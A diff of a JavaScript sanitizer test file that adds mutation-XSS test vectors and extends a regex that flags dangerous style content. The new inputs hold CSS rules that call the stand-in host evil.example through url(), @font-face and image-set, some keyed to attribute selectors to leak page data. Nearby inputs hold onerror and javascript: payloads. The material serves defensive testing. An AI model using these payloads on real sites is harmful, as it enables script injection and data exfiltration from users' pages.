@@ -34,7 +34,7 @@
     ['mxss', 'caret placeholder', '<p title="{$caret}">x{$caret}<img src=x onerror=alert(1)></p>'],
     ['mxss', 'style breaks out', '<div><style>p{color:red}</style><img src=x onerror=alert(1)><style>a{}</sty' + 'le><img src=x onerror=alert(2)></style></div>'],
     ['mxss', 'style scheme', '<div><style>p{background:url(javascript:alert(1))}</style><style type="text/css" onload="alert(2)">p{}</style><p>x</p></div>'],
-    ['mxss', 'style fetches', '<div><style>p[title^=a]{background:url(https://evil.example/a)}</style><style>@font-face{font-family:k;src:url(//evil.example/k.woff);unicode-range:U+61}body{font-family:k}</style><style>p{background:image-set("https://evil.example/b" 1x)}</style><style>@media all{p{background:url(/x)}}</style><p>x</p></div>'],
+    ['mxss', 'style fetches', '<div><style>p[title^=a]{background:url(https://evil.example/a)}</style><style>@font-face{font-family:k;src:url(//evil.example/k.woff);unicode-range:U+61}body{font-family:k}</style><style>p{background:image-set("https://evil.example/b" 1x)}</style><style>@media all{p{background:url(/x)}}</style><style>p[title^=a]{background:url("https://evil.example/c)")}</style><style>p{background:url(\'https://evil.example/d"\')}</style><style>p{background:url("data:image/png;x" ) , url("https://evil.example/e)")}</style><style>p{background:url(/**/"https://evil.example/f")}</style><p>x</p></div>'],
     ['mxss', 'style caret', '<div><style>p{}{$caret}</style><p>x</p></div>'],
     ['other', 'whole document', '<html><head><script>alert(1)</script></head><body data-mce-style="x" onload="alert(1)"><p data-mce-bogus="1">x</p></body></html>']
   ];
@@ -75,7 +75,7 @@
       if (/^(script|noscript|iframe|frame|object|embed|video|audio|source|meta|base|link|svg|math)$/.test(tag)) {
         found.push('element ' + tag);
       }
-      if (tag === 'style' && /javascript:|expression|@import|@font-face|image-set|url\(\s*["']?(https?:|\/)|<|\$|mce_marker/i.test(n.textContent)) {
+      if (tag === 'style' && /javascript:|expression|@import|@font-face|image-set|evil\.example|url\(\s*["']?(https?:|\/)|<|\$|mce_marker/i.test(n.textContent)) {
         found.push('style ' + n.textContent);
       }
       Array.prototype.forEach.call(n.attributes, function (a) {
